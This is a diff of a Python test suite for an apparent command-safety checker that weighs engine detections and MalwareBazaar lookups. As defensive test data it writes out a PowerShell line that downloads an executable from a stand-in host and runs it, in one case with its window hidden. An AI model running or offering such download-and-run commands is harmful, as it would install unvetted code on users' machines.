@@ -290,9 +290,13 @@ def test_the_silence_of_malwarebazaar_proves_nothing():
     assert any("cymru" in url for url, _ in with_bazaar(None, Engines("unknown")).web.asked)
 
 
-def test_malwarebazaar_is_not_asked_when_virustotal_has_settled_it():
-    report = with_bazaar("PureRAT", Engines("malware"))
-    assert not any(BAZAAR in url for url, _ in report.web.asked)
+def test_malwarebazaar_is_asked_even_when_the_engines_agree():
+    """Fifty engines are opinions, and a sample that somebody analysed is a proof."""
+    engines = Engines()
+    engines.look_up = lambda _: Reputation("detected", 50, 70, "lumma")
+    assert with_bazaar(None, engines).answer == "check"
+    report = with_bazaar("PureRAT", engines)
+    assert any(BAZAAR in url for url, _ in report.web.asked) and report.answer == "stop"
     assert [s.rule for s in report.signals].count("known_malware") == 1
 
 
@@ -308,14 +312,17 @@ def test_an_established_project_does_not_excuse_a_sample():
     assert not next(step for step in report.steps if step.kind == "program").verified
 
 
-def test_a_known_malware_is_enough():
+@pytest.mark.parametrize(
+    ("how", "answer"), [(".\\x.exe", "check"), ("Start-Process x.exe -WindowStyle Hidden", "stop")]
+)
+def test_engines_that_name_a_malware_need_another_sign(how, answer):
     engines = Engines()
-    engines.look_up = lambda _: Reputation("malware", 50, 70, "lumma")
+    engines.look_up = lambda _: Reputation("detected", 50, 70, "lumma")
     report = check(
-        "iwr https://a.example/x.exe -OutFile x.exe; .\\x.exe", {"https://a.example/x.exe": b"MZ"}, engines
+        f"iwr https://a.example/x.exe -OutFile x.exe; {how}", {"https://a.example/x.exe": b"MZ"}, engines
     )
-    assert report.answer == "stop"
-    assert [s.evidence for s in report.reasons] == ["50/70 lumma"]
+    assert report.answer == answer
+    assert "50/70 lumma" in [s.evidence for s in report.reasons]
 
 
 def test_vague_detections_alone_do_not_stop():
